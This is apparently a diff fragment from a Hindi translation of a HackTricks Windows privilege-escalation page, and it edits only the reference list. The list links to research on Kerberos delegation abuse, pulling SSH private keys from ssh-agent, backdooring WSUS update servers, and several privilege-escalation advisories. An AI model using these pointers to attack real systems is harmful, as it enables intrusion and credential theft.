-- [37] [blog.ropnop.com - Windows 10 Ssh Agent से Ssh Private Keys निकालना](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent)
-- [38] [SpecterOps – Enterprise Update Servers को Backdoor Factories में बदलना (0_o) – भाग 1](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-1/)
-- [39] [SpecterOps – Enterprise Update Servers को Backdoor Factories में बदलना (0_o) – भाग 2](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-2/)
+- [36] [research.nccgroup.com - Kerberos रिसोर्स-बेस्ड कंस्ट्रेन्ड डेलिगेशन: जब इमेज में बदलाव से प्रिविलेज एस्केलेशन होता है](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation)
+- [37] [blog.ropnop.com - Windows 10 Ssh Agent से Ssh निजी कुंजियाँ निकालना](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent)
+- [38] [SpecterOps – एंटरप्राइज़ अपडेट सर्वरों को बैकडोर फ़ैक्टरियों में बदलना (0_o) – भाग 1](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-1/)
+- [39] [SpecterOps – एंटरप्राइज़ अपडेट सर्वरों को बैकडोर फ़ैक्टरियों में बदलना (0_o) – भाग 2](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-2/)
 - [40] [bagelByt3s – NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious)
-- [41] [Exodus Intelligence - Microsoft Windows Installer Folder Delete Privilege Escalation](https://blog.exodusintel.com/2026/07/06/microsoft-windows-installer-folder-delete-privilege-escalation/)
-- [42] [Microsoft Security Response Center - CVE-2025-27727](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-27727)
-- [43] [MDSec - Total Recall: NT AUTHORITY\SYSTEM तक अपने कदमों का पता लगाना](https://www.mdsec.co.uk/2026/02/total-recall-retracing-your-steps-back-to-nt-authoritysystem/)
-- [44] [NCC Group - Windows MIDI Services shared-memory offsets Privilege Escalation advisory](https://nccgroup.com/research/technical-advisory-microsoft-windows-midi-service-module-escalation-of-privileges-cve-2026-62688)
+- [41] [Exodus Intelligence - Microsoft Windows Installer फ़ोल्डर डिलीट प्रिविलेज एस्केलेशन](https://blog.exodusintel.com/2026/07/06/microsoft-windows-installer-folder-delete-privilege-escalation/)
+- [42] [माइक्रोसॉफ्ट सुरक्षा प्रतिक्रिया केंद्र - CVE-2025-27727](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-27727)
+- [43] [MDSec - Total Recall: NT तक अपने कदमों के निशान फिर से खोजना AUTHORITY\SYSTEM](https://www.mdsec.co.uk/2026/02/total-recall-retracing-your-steps-back-to-nt-authoritysystem/)
+- [44] [NCC Group - Windows MIDI Services साझा-मेमोरी ऑफ़सेट प्रिविलेज एस्केलेशन सलाह](https://nccgroup.com/research/technical-advisory-microsoft-windows-midi-service-module-escalation-of-privileges-cve-2026-62688)
 {{#include ../../banners/hacktricks-training.md}}
